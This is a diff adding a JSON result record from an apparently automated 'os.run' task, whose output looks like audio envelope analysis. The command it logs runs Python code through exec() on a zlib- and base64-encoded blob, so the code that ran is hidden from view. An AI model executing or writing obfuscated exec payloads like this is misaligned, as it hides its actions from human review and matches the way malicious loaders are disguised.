@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-ig-df4-audio-001",
+  "replyTo": "task-20261129-ig-df4-audio-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:03:53.938681+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqFUdFu2yAUfecrkPYApITYUtIHRzxsaydtXatJrfoSRRWxcYaEMbpA5vz9wF26Pkwako+5F87h6Fwz+BEiDungYWx1CFwBqDPyknxuVt+MS2F5rzujVsaFqI6ghpebfv3Fhof7u2cQg18TdJZ/+QKSozvS94PXR8LJ8pRBA4xQCkO4Lz1XCtVmrOddOayvq6oqVZ8h1NdW5783Xjc12fNW+ZhAv4wp+hTlEyTNRIhdrpGSs2kxIyU/Cdsq0cM4HM5RB3pm2wBylke/jJPGRVqJarMIwJB2J7nbo34EbLBxGJQ7alpxqx1VbJnv8/yxBuG8glQ705ir3NlvcaYK5b12HYUxZaQhDXRaTLioTUUtsFVhLxaV2DCGPJS3ye3DM+GZ/db4cfvxjvBBTVQdAj2xWeBUBFRmfcDBZDutxp2Ouo0I/pe3cf34Lm41J/qq8Soh3WiClst11X1qOlmJenNJ3iVry/7fmfOopz/pX8w/fv1O+M7Onu0cYZlLHrkI3ppojcszYNj0+OKBlFt2z9BvExnL6w==')).decode())\nENV [3926, 4116, 4340, 3522, 2908, 5222, 5807, 4377, 4131, 3900, 5864, 6328, 4321, 4037, 3326, 2775, 7124, 4534, 3811, 3486, 2804, 4814, 5221, 4447, 4051, 3835, 3777, 4185, 3678, 3482, 3454, 6201, 5201, 4441, 2991, 2426, 2134, 3046, 2669, 2839, 2732, 3253, 4751, 3619, 2952, 2534, 4954, 4379, 4194, 4589, 4317, 4909, 6218, 4407, 4351, 2975, 3305, 3865, 3600, 3379, 3329, 3314, 4949, 5278, 4025, 4072, 3265, 4299, 4134, 4494, 1408, 3, 0]\nPEAK 21387\nSIL []\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-103353.log",
+    "duration_ms": 2522,
+    "success": true
+  }
+}
